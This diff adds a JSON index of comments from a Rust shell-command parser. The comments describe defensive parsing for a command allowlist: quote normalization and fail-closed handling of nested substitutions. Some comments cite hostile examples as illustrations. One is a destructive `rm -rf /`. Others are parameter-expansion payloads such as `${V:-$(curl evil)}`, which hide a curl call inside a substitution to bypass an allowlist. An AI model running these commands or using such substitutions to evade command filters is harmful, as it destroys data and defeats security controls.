@@ -1,0 +1,192 @@
+{
+  "commit": "1ee5d079e0c70319134f3579db345be210b808bb",
+  "source": "crates/shell_command_parser/src/shell_command_parser.rs",
+  "comments": [
+    {
+      "marker": "RUST_COMMENT_001_L563",
+      "source_line": 563,
+      "text": "// Build a normalized command string from individual words, stripping shell",
+      "v_file": "shellcommandparser/source_comments.v"
+    },
+    {
+      "marker": "RUST_COMMENT_002_L564",
+      "source_line": 564,
+      "text": "// quotes so that security patterns match regardless of quoting style.",
+      "v_file": "shellcommandparser/source_comments.v"
+    },
+    {
+      "marker": "RUST_COMMENT_003_L565",
+      "source_line": 565,
+      "text": "// For example, both `rm -rf '/'` and `rm -rf /` normalize to \"rm -rf /\".",
+      "v_file": "shellcommandparser/source_comments.v"
+    },
+    {
+      "marker": "RUST_COMMENT_004_L566",
+      "source_line": 566,
+      "text": "//",
+      "v_file": "shellcommandparser/source_comments.v"
+    },
+    {
+      "marker": "RUST_COMMENT_005_L567",
+      "source_line": 567,
+      "text": "// If any word fails to normalize, we return None so that `extract_commands`",
+      "v_file": "shellcommandparser/source_comments.v"
+    },
+    {
+      "marker": "RUST_COMMENT_006_L568",
+      "source_line": 568,
+      "text": "// returns None — the same as a shell parse failure. The caller then falls",
+      "v_file": "shellcommandparser/source_comments.v"
+    },
+    {
+      "marker": "RUST_COMMENT_007_L569",
+      "source_line": 569,
+      "text": "// back to raw-input matching with always_allow disabled.",
+      "v_file": "shellcommandparser/source_comments.v"
+    },
+    {
+      "marker": "RUST_COMMENT_008_L637",
+      "source_line": 637,
+      "text": "// Extract nested commands from command substitutions, process substitutions, etc.",
+      "v_file": "shellcommandparser/source_comments.v"
+    },
+    {
+      "marker": "RUST_COMMENT_009_L650",
+      "source_line": 650,
+      "text": "/// Normalizes a shell word by stripping quoting syntax and returning the",
+      "v_file": "shellcommandparser/source_comments.v"
+    },
+    {
+      "marker": "RUST_COMMENT_010_L651",
+      "source_line": 651,
+      "text": "/// semantic (unquoted) value. Returns `None` if word parsing fails.",
+      "v_file": "shellcommandparser/source_comments.v"
+    },
+    {
+      "marker": "RUST_COMMENT_011_L698",
+      "source_line": 698,
+      "text": "// For parameter expansions, command substitutions, and arithmetic expressions,",
+      "v_file": "shellcommandparser/source_comments.v"
+    },
+    {
+      "marker": "RUST_COMMENT_012_L699",
+      "source_line": 699,
+      "text": "// preserve the original source text so that patterns like `\\$HOME` continue",
+      "v_file": "shellcommandparser/source_comments.v"
+    },
+    {
+      "marker": "RUST_COMMENT_013_L700",
+      "source_line": 700,
+      "text": "// to match.",
+      "v_file": "shellcommandparser/source_comments.v"
+    },
+    {
+      "marker": "RUST_COMMENT_014_L729",
+      "source_line": 729,
+      "text": "// The parser pairs DuplicateInput/DuplicateOutput with",
+      "v_file": "shellcommandparser/source_comments.v"
+    },
+    {
+      "marker": "RUST_COMMENT_015_L730",
+      "source_line": 730,
+      "text": "// IoFileRedirectTarget::Duplicate (not Filename), so the",
+      "v_file": "shellcommandparser/source_comments.v"
+    },
+    {
+      "marker": "RUST_COMMENT_016_L731",
+      "source_line": 731,
+      "text": "// target match above will return Skip before we reach here.",
+      "v_file": "shellcommandparser/source_comments.v"
+    },
+    {
+      "marker": "RUST_COMMENT_017_L732",
+      "source_line": 732,
+      "text": "// These arms are kept for defensiveness.",
+      "v_file": "shellcommandparser/source_comments.v"
+    },
+    {
+      "marker": "RUST_COMMENT_018_L879",
+      "source_line": 879,
+      "text": "// The arithmetic body may contain `$(...)` or `${...}` that bash will",
+      "v_file": "shellcommandparser/source_comments.v"
+    },
+    {
+      "marker": "RUST_COMMENT_019_L880",
+      "source_line": 880,
+      "text": "// evaluate before doing arithmetic. Re-parse to extract those.",
+      "v_file": "shellcommandparser/source_comments.v"
+    },
+    {
+      "marker": "RUST_COMMENT_020_L881",
+      "source_line": 881,
+      "text": "// We propagate parse failures with `?` so that callers fail closed",
+      "v_file": "shellcommandparser/source_comments.v"
+    },
+    {
+      "marker": "RUST_COMMENT_021_L882",
+      "source_line": 882,
+      "text": "// (treating the whole input as a parse failure) rather than silently",
+      "v_file": "shellcommandparser/source_comments.v"
+    },
+    {
+      "marker": "RUST_COMMENT_022_L883",
+      "source_line": 883,
+      "text": "// dropping commands hidden inside content brush couldn't tokenize.",
+      "v_file": "shellcommandparser/source_comments.v"
+    },
+    {
+      "marker": "RUST_COMMENT_023_L898",
+      "source_line": 898,
+      "text": "/// Re-parses a string as a bash word and recurses into its pieces to extract",
+      "v_file": "shellcommandparser/source_comments.v"
+    },
+    {
+      "marker": "RUST_COMMENT_024_L899",
+      "source_line": 899,
+      "text": "/// any nested command substitutions. Returns `None` (failing closed) if brush",
+      "v_file": "shellcommandparser/source_comments.v"
+    },
+    {
+      "marker": "RUST_COMMENT_025_L900",
+      "source_line": 900,
+      "text": "/// cannot tokenize the input, so callers treat allowlist decisions about this",
+      "v_file": "shellcommandparser/source_comments.v"
+    },
+    {
+      "marker": "RUST_COMMENT_026_L901",
+      "source_line": 901,
+      "text": "/// input as untrusted.",
+      "v_file": "shellcommandparser/source_comments.v"
+    },
+    {
+      "marker": "RUST_COMMENT_027_L911",
+      "source_line": 911,
+      "text": "/// Recurses into the string-typed fields of a parameter expansion that bash",
+      "v_file": "shellcommandparser/source_comments.v"
+    },
+    {
+      "marker": "RUST_COMMENT_028_L912",
+      "source_line": 912,
+      "text": "/// will subject to command substitution at expansion time, mirroring the",
+      "v_file": "shellcommandparser/source_comments.v"
+    },
+    {
+      "marker": "RUST_COMMENT_029_L913",
+      "source_line": 913,
+      "text": "/// arithmetic expansion handling. Failing to extend this when adding new",
+      "v_file": "shellcommandparser/source_comments.v"
+    },
+    {
+      "marker": "RUST_COMMENT_030_L914",
+      "source_line": 914,
+      "text": "/// `ParameterExpr` variants risks an allowlist bypass via e.g.",
+      "v_file": "shellcommandparser/source_comments.v"
+    },
+    {
+      "marker": "RUST_COMMENT_031_L915",
+      "source_line": 915,
+      "text": "/// `${V:-$(curl evil)}`, `${V/pat/$(curl evil)}`, `${V:$(($(curl))):1}`.",
+      "v_file": "shellcommandparser/source_comments.v"
+    }
+  ]
+}
